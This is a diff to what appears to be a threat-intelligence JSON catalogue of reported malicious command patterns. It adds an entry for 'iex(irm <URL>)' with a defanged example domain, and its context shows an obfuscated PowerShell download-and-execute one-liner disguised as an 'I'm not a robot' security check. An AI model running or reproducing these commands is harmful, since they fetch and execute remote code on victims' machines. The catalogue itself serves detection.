@@ -1468,6 +1468,19 @@
     ]
   },
   {
+    "Pattern": "iex(irm <URL>)",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-15T17:26:23.546000+00:00",
+    "LastSeen": "2026-12-15T17:26:23.546000+00:00",
+    "ReportIds": [
+      "cmxoz3w8h17lr0oml1f19bx0w"
+    ],
+    "PayloadExamples": [
+      "iex(irm nersdeoyioyrpr[.]com/h)"
+    ]
+  },
+  {
     "Pattern": "powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
